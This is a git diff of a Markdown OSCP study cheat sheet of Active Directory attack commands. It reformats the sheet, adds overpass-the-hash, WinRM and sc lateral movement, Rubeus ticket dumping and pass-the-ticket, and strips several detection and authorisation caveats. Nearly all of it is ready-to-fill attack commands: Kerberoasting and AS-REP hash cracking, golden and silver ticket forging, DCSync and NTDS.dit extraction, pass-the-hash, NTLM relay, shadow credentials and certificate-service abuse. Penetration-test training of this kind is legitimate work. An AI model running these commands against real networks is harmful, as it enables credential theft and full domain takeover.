@@ -1,17 +1,22 @@
 ---
-title: "Active Directory commands"
-tags: [oscp, reference]
+title: Active Directory commands
+description: Commands preserved from the original reference. Replace angle-bracket
+  placeholders before running; check your installed tool’s help for version-specific
+  options.
+tags:
+  - oscp
+  - reference
 ---
 
 # Active Directory commands
 
-[Practice methodology](../../README.md#practice-exam-workflow) · [Reference index](00-Reference-Index.md)
+[[README#Practice exam workflow|Practice methodology]] · [[OSCP/Reference/00-Reference-Index|Reference index]]
 
 Commands preserved from the original reference. Replace angle-bracket placeholders before running; check your installed tool’s help for version-specific options.
 
 ## Active Directory
 
-### Manual Enumeration
+### Manual enumeration
 
 ```powershell
 net user /domain                                                               # list domain users
@@ -27,24 +32,24 @@ Get-NetSession -ComputerName <RHOST>                                           #
 Convert-SidToName S-1-5-21-...                                                 # resolve SID to name
 ```
 
-### Object Permission Enumeration
+### Object permission enumeration
 
-| Permission | Description |
-| --- | --- |
-| GenericAll | Full permissions on object |
-| GenericWrite | Edit certain attributes |
-| WriteOwner | Change ownership |
-| WriteDACL | Edit ACEs |
-| AllExtendedRights | Change/reset password |
-| ForceChangePassword | Password change |
-| Self (Self-Membership) | Add self to group |
+| Permission             | Description                |
+|------------------------|----------------------------|
+| GenericAll             | Full permissions on object |
+| GenericWrite           | Edit certain attributes    |
+| WriteOwner             | Change ownership           |
+| WriteDACL              | Edit ACEs                  |
+| AllExtendedRights      | Change/reset password      |
+| ForceChangePassword    | Password change            |
+| Self (Self-Membership) | Add self to group          |
 
 ```powershell
 Get-ObjectAcl -Identity <USERNAME>                                                                                                     # enumerate object ACLs
 Get-ObjectAcl -Identity "<GROUP>" | ? {$_.ActiveDirectoryRights -eq "GenericAll"} | select SecurityIdentifier,ActiveDirectoryRights    # find GenericAll rights
 ```
 
-### AS-REP Roasting
+### AS-REP roasting
 
 ```bash
 impacket-GetNPUsers <DOMAIN>/ -usersfile usernames.txt -format hashcat -outputfile hashes.asreproast         # unauthenticated AS-REP roast users
@@ -62,9 +67,7 @@ faketime 'now + 8 hours' impacket-GetUserSPNs -dc-ip <RHOST> -request <DOMAIN>/<
 hashcat -m 13100 hashes.kerberoast /PATH/TO/WORDLIST -r /usr/share/hashcat/rules/best64.rule                               # crack Kerberoast hashes
 ```
 
-Kerberoasting requests service tickets for accounts with SPNs and tests the ticket-derived material offline. A high volume of service-ticket requests, especially RC4-HMAC (etype 23) requests for privileged user-backed SPNs, is a useful detection signal; it is not proof of compromise by itself.
-
-### Silver Tickets
+### Silver tickets
 
 ```bash
 # Gather: NTLM of service account, Domain SID, Target SPN
@@ -75,30 +78,13 @@ mimikatz                                     # kerberos::golden /sid:<SID> /doma
 klist                                        # confirm injected silver ticket
 ```
 
-A Silver Ticket is a forged service ticket for a specific SPN and is keyed with that service account's secret. It does not require the KDC to issue the ticket, but the target service may perform additional validation. Example Rubeus form:
-
-```powershell
-Rubeus.exe silver /service:cifs/<HOST> /rc4:<SERVICE_ACCOUNT_NT_HASH> /sid:<DOMAIN_SID> /user:<TICKET_USER> /ptt
-klist
-dir \\<HOST>\c$
-```
-
-### Golden Tickets
+### Golden tickets
 
 ```bash
 mimikatz                      # lsadump::lsa /patch                    # get krbtgt hash
 mimikatz                      # kerberos::golden /user:Administrator /domain:<DOMAIN> /sid:<SID> /krbtgt:<HASH> /ptt
 .\PsExec.exe \\<RHOST> cmd    # use hostname, not IP
 ```
-
-Golden Tickets are forged TGTs. The `krbtgt` account's NT hash or AES key is the relevant KDC key; the domain name and domain SID are also needed. A compromised KDC key can be used to forge ticket authorization data (PAC) with chosen group membership. With Impacket, select the generated ccache using `KRB5CCNAME`:
-
-```bash
-impacket-ticketer -domain <DOMAIN> -domain-sid <DOMAIN_SID> -nthash <KRBTGT_NT_HASH> Administrator
-export KRB5CCNAME=Administrator.ccache
-```
-
-The normal TGT lifetime is commonly 10 hours, subject to domain policy. Forged-ticket acceptance depends on the target's PAC/KDC validation behavior and patch level; do not assume that an arbitrary username or group set will be accepted.
 
 ### DCSync
 
@@ -107,9 +93,7 @@ mimikatz                                                                        
 impacket-secretsdump -just-dc-user Administrator <DOMAIN>/<USERNAME>:"<PASSWORD>"@<RHOST>    # DCSync one user with Impacket
 ```
 
-DCSync abuses directory replication rights; Domain Admin membership is one way to have them, but is not a technical requirement. Request only the account material needed for the authorized objective. The `krbtgt` hash enables Golden Ticket forgery.
-
-### Pass the Hash
+### Pass the hash
 
 ```bash
 impacket-wmiexec -hashes :<NTLM_HASH> Administrator@<RHOST>                                   # pass-the-hash with WMIExec
@@ -117,7 +101,17 @@ impacket-psexec <DOMAIN>/administrator@<RHOST> -hashes <LM_HASH>:<NTLM_HASH>    
 xfreerdp /v:<RHOST> /u:<USERNAME> /d:<DOMAIN> /pth:'<HASH>' /dynamic-resolution +clipboard    # pass-the-hash with RDP
 ```
 
-### Lateral Movement
+### Overpass the hash (pass-the-key)
+
+Turn an NTLM hash into a Kerberos TGT, then authenticate with the ticket — useful when a host blocks NTLM but allows Kerberos.
+
+```bash
+impacket-getTGT <DOMAIN>/<USERNAME> -hashes :<NTLM_HASH>      # request a TGT using the NT hash
+export KRB5CCNAME=<USERNAME>.ccache                           # point tools at the ticket cache
+impacket-psexec <DOMAIN>/<USERNAME>@<RHOST> -k -no-pass       # authenticate with the ticket (Kerberos)
+```
+
+### Lateral movement
 
 ```powershell
 # WMI
@@ -131,28 +125,50 @@ winrs -r:<RHOST> -u:<USERNAME> -p:<PASSWORD> "powershell -nop -w hidden -e <B64>
 .\PsExec64.exe -i \\<RHOST> -u <DOMAIN>\<USERNAME> -p <PASSWORD> cmd    # interactive remote cmd with PsExec
 ```
 
-### Volume Shadow Copy (ntds.dit)
+PsExec flags worth knowing: `-c` copy the exe to the target (`-f` to overwrite), `-s` run as SYSTEM, `-h` run elevated, `-i` interactive, `@targets.txt` run across many hosts.
 
-```cmd
-vssadmin.exe list shadows                                                                     # inspect existing snapshots first
-vssadmin.exe create shadow /for=C:                                                            # create only if no suitable snapshot exists and permitted
-copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy<N>\windows\ntds\ntds.dit C:\ntds.dit.bak    # copy ntds.dit from the selected shadow copy
-reg.exe save hklm\system C:\system.bak                                                        # save SYSTEM hive
+```powershell
+# WinRM from PowerShell (needs admin + reachable 5985/5986)
+Test-WSMan -ComputerName <RHOST>                                                             # confirm WinRM is listening
+Test-NetConnection -ComputerName <RHOST> -CommonTCPPort WINRM                                # confirm the port is open
+$cred = Get-Credential                                                                       # prompt for creds
+Invoke-Command -ComputerName <RHOST> -Credential $cred -ScriptBlock { whoami; hostname }     # run commands remotely
+# Inline credential (no prompt)
+$cred = New-Object System.Management.Automation.PSCredential('<DOMAIN>\<USERNAME>', (ConvertTo-SecureString '<PASSWORD>' -AsPlainText -Force))
+
+# SMB sessions (net use) — SSO, explicit creds, or mount a share
+net use \\<RHOST>                                              # authenticate with current (SSO) context
+net use \\<RHOST> /u:<DOMAIN>\<USERNAME> <PASSWORD>           # authenticate with explicit creds
+net use * \\<RHOST>\<SHARE> /u:<USERNAME> <PASSWORD>         # mount share to next free drive letter
+
+# Service control (sc) over an established SMB session — convert a command into a service
+sc \\<RHOST> query state= all                                 # list all services (find the SERVICE_NAME, not display name)
+sc \\<RHOST> qc <SERVICE>                                     # show a service's binpath/config
+sc \\<RHOST> config <SERVICE> start= demand                   # enable a disabled service before starting
+sc \\<RHOST> start <SERVICE>                                  # start it
 ```
+
+### Kerberos ticket reuse
+
+With administrator rights on a host, tickets already in memory can be reused — no password or hash needed.
 
 ```bash
-impacket-secretsdump -ntds ntds.dit.bak -system system.bak LOCAL                              # dump domain hashes offline
+.\Rubeus.exe dump /nowrap        # extract TGTs/STs from other logon sessions
+.\Rubeus.exe ptt /ticket:<KIRBI_OR_BASE64>    # inject a ticket into the current session, then act as that identity
 ```
 
-Check for a usable existing snapshot before creating one. If no suitable copy exists and the engagement permits it, `vssadmin create shadow /for=C:` can create a snapshot; use the actual `HarddiskVolumeShadowCopy<N>` identifier reported by the system. NTDSUtil's Install From Media (IFM) workflow is an administrative backup method that can include the directory database and registry hives; handle the resulting files as credential material.
+### Skeleton key (lab only — never in production)
 
-### DCShadow
+In-memory DC patch (`mimikatz misc::skeleton`) that adds a universal backdoor password (`mimikatz`) alongside each account's real password. RC4 only, non-persistent (gone on reboot), and must be applied to every DC. Remediation is a DC reboot. Destructive and detectable — note it as a concept; do not run it on a real engagement.
 
-DCShadow temporarily registers a rogue domain controller and uses directory replication to push changes. Its replicated changes may not have the usual originating write events on the target DC. Detection can include directory-service object creation/deletion events (including event IDs 5137 and 5141), unexpected DC registrations, and replication metadata; absence of one event is not proof that no change occurred.
+### Volume shadow copy (NTDS.dit)
 
-### Skeleton Key
-
-Skeleton Key is an in-memory domain-controller modification that can accept a known alternate password while existing user passwords continue to work. It generally must be applied to each relevant DC and is removed by a reboot unless another mechanism restores it. Treat it as high-impact persistence and include it only in an explicitly authorized test.
+```bash
+vshadow.exe -nw -p C:                                                                         # create C: volume shadow copy
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\windows\ntds\ntds.dit C:\ntds.dit.bak    # copy ntds.dit from shadow copy
+reg.exe save hklm\system C:\system.bak                                                        # save SYSTEM hive
+impacket-secretsdump -ntds ntds.dit.bak -system system.bak LOCAL                              # dump domain hashes offline
+```
 
 ## AD CS (Active Directory Certificate Services)
 
@@ -160,17 +176,17 @@ Skeleton Key is an in-memory domain-controller modification that can accept a kn
 certipy find -username <USERNAME>@<DOMAIN> -password <PASSWORD> -dc-ip <RHOST> -vulnerable -stdout    # enumerate vulnerable AD CS templates
 ```
 
-| ESC | Technique |
-| --- | --- |
-| ESC1 | Misconfigured template — enroll with alt UPN |
-| ESC2 | Any Purpose EKU abuse |
-| ESC3 | Enrollment agent template |
-| ESC4 | Writable template ACL |
-| ESC6 | EDITF_ATTRIBUTESUBJECTALTNAME2 on CA |
-| ESC7 | Vulnerable CA ACL |
-| ESC8 | NTLM relay to AD CS HTTP |
-| ESC9 | No security extensions |
-| ESC10 | Weak certificate mappings |
+| ESC   | Technique                                    |
+|-------|----------------------------------------------|
+| ESC1  | Misconfigured template — enroll with alt UPN |
+| ESC2  | Any Purpose EKU abuse                        |
+| ESC3  | Enrollment agent template                    |
+| ESC4  | Writable template ACL                        |
+| ESC6  | EDITF_ATTRIBUTESUBJECTALTNAME2 on CA         |
+| ESC7  | Vulnerable CA ACL                            |
+| ESC8  | NTLM relay to AD CS HTTP                     |
+| ESC9  | No security extensions                       |
+| ESC10 | Weak certificate mappings                    |
 
 ```bash
 # ESC1
@@ -206,6 +222,19 @@ KRB5CCNAME=user.name.ccache faketime 'now + 8 hours' bloodhound-python -k -u use
 # Kerberos time skew
 faketime 'now + 8 hours' bloodhound-python -u <USERNAME> -p <PASSWORD> -d <DOMAIN> -dc <DOMAIN> -c all --disable-autogc    # collect while offsetting clock
 ```
+
+BloodHound uses Neo4j and graph theory to map group memberships, nested groups, sessions, and ACLs into attack paths.
+
+**Ingestors:** `SharpHound` (official C#/PowerShell, run on a domain host), `bloodhound-python` (above), `rusthound` (Rust). Common `-c` collection methods:
+
+| Method         | Collects                                              |
+|----------------|-------------------------------------------------------|
+| `Default`      | Group membership, sessions, trusts, ACLs, local admin |
+| `All`          | Everything except `GPOLocalGroup`                     |
+| `DCOnly`       | LDAP-only, no host touch (stealthy)                   |
+| `ComputerOnly` | Sessions + local-group data from hosts                |
+
+**Workflow:** after import, tag compromised accounts as **Owned Principals** and objectives (Domain Admins, DB/file servers) as **High Value Targets**, then run built-in queries such as *Find Shortest Paths to Domain Admins*, *Shortest Paths from Owned Principals*, and *Find Principals with DCSync Rights*.
 
 ## NetExec
 
@@ -385,7 +414,11 @@ evil-winrm -i <RHOST> -c /PATH/TO/<CERT>.crt -k /PATH/TO/<KEY>.key -u <USERNAME>
 evil-winrm -i <RHOST> -r <REALM>                                                       # open WinRM shell using Kerberos realm
 ```
 
-## Impacket Reference
+> [!warning] Evil-WinRM Kerberos pitfalls (`-r <REALM>`)
+> - **IP triggers a reverse-DNS prompt.** Kerberos needs an FQDN; passing `-i <IP>` makes Evil-WinRM offer a reverse lookup. Avoid it: add `<IP> <host>.<domain>` to `/etc/hosts` and connect by FQDN (`-i <host>.<domain>`).
+> - **`No Kerberos credentials available` / `gss_init_sec_context ... GSS_S_COMPLETE`** means the ccache is empty or expired. Recover with: `klist` (check for a TGT) → `kinit <USER>@<REALM>` (or the [[OSCP/Reference/Access-and-Transfers#Inline krb5.conf without editing /etc/krb5.conf|inline-config trick]]) → `export KRB5CCNAME=<FILE>.ccache` → retry.
+
+## Impacket reference
 
 ```bash
 impacket-GetADUsers -all -dc-ip <RHOST> <DOMAIN>/                                                     # enumerate AD users
@@ -394,11 +427,8 @@ impacket-GetUserSPNs <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <RHOST> -request     
 impacket-lookupsid <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST>                                             # enumerate SIDs and users
 impacket-secretsdump <DOMAIN>/<USERNAME>@<RHOST>                                                      # dump remote secrets
 impacket-secretsdump -sam SAM -security SECURITY -system SYSTEM LOCAL                                 # dump local hives offline
-impacket-wmiexec <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST> whoami                                       # run a one-off command through WMI
-impacket-wmiexec <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST> "net user <USERNAME>"                        # query an account on the remote Windows host
 impacket-psexec <USERNAME>@<RHOST>                                                                    # execute shell with PsExec
 impacket-wmiexec <DOMAIN>/<USERNAME>@<RHOST> -k -no-pass                                              # execute shell with Kerberos WMI
-impacket-smbexec <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST>                                               # execute commands over SMB
 impacket-smbclient <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST>                                             # connect to SMB with Impacket
 impacket-ntlmrelayx -t ldap://<RHOST> --no-wcf-server --escalate-user <USERNAME>                      # relay NTLM to LDAP and grant rights
 impacket-findDelegation <DOMAIN>/<USERNAME> -hashes :<HASH>                                           # enumerate delegation with hash
@@ -408,8 +438,6 @@ impacket-getTGT <DOMAIN>/<USERNAME>:<PASSWORD>                                  
 export KRB5CCNAME=<USERNAME>.ccache                        # select Kerberos ccache
 impacket-psexec <DOMAIN>/<USERNAME>@<RHOST> -k -no-pass    # PsExec using Kerberos ticket
 ```
-
-`smbexec` returns command output through a share. Depending on the mode, it may write output to a target share or use a locally hosted SMB server; server mode commonly needs permission to bind TCP/445. `smbclient` is for interactive share/file operations, not command execution.
 
 ## bloodyAD
 
@@ -444,7 +472,7 @@ python3 dnstool.py -u '<DOMAIN>\<ACCOUNT>$' --hashes ':<NTLM_HASH>' -r <HOSTNAME
 nslookup <HOSTNAME>.<DOMAIN> <DC_IP>                                                                                    # verify DNS record from DC
 ```
 
-## Shadow Credentials
+## Shadow credentials
 
 ```bash
 certipy-ad shadow auto -u '<USERNAME>@<DOMAIN>' -k -account '<ACCOUNT>$' -dc-ip <DC_IP> -target <DC_FQDN>                    # Abuses shadow credentials to obtain Kerberos auth as a target account. GenericWrite
@@ -473,6 +501,10 @@ python3 passthecert.py -domain '<DOMAIN>' -dc-host '<DOMAIN>' -action 'modify_us
 .\Rubeus.exe ptt /ticket:<KIRBI_FILE>                                          # pass Kerberos ticket
 ```
 
+**Pass-the-ticket (mimikatz):** on the source, `kerberos::tgt` to list and `kerberos::list /export` to save the `.kirbi`; copy it to the new system, then `kerberos::ptt <file>.kirbi` to load it into memory (`klist`/`kerberos::list` to confirm) and use any Kerberos-aware tool (e.g. PsExec) as that identity. On Linux, `export KRB5CCNAME=<file>.ccache` instead of `ptt`.
+
+![[OSCP/_images/pass-the-ticket-mimikatz-walkthrough.png|Pass-the-ticket with mimikatz: list the TGT, export it, load it on a new system, verify, then execute as the imported identity]]
+
 ## RunasCs
 
 ```bash
@@ -495,7 +527,7 @@ powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck"            
 powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended -Report PrivescCheck_$($env:COMPUTERNAME) -Format TXT,HTML"    # run extended PrivescCheck report
 ```
 
-## Account Operators Group → DCSync Path
+## Account operators group → DCSync path
 
 ```bash
 net user <USERNAME> <PASSWORD> /add /domain                 # add domain user
@@ -505,7 +537,7 @@ Add-DomainObjectAcl -Credential $cred -TargetIdentity "DC=<DOMAIN>,DC=<DOMAIN>" 
 impacket-secretsdump '<USERNAME>:<PASSWORD>@<RHOST>'                                                                            # dump domain secrets with new rights
 ```
 
-## WSUS Testing
+## WSUS testing
 
 ```bash
 sudo apt install pipx python3-nftables                   # install wsuks prerequisites on Debian/Kali
@@ -515,7 +547,7 @@ sudo wsuks --help                                        # show WSUS testing opt
 wget https://live.sysinternals.com/tools/PsExec64.exe    # download PsExec64 for authorized lab payload testing
 ```
 
-## rpcclient
+## Rpcclient
 
 ```bash
 rpcclient -U "" <RHOST>                                                   # connect anonymously to RPC
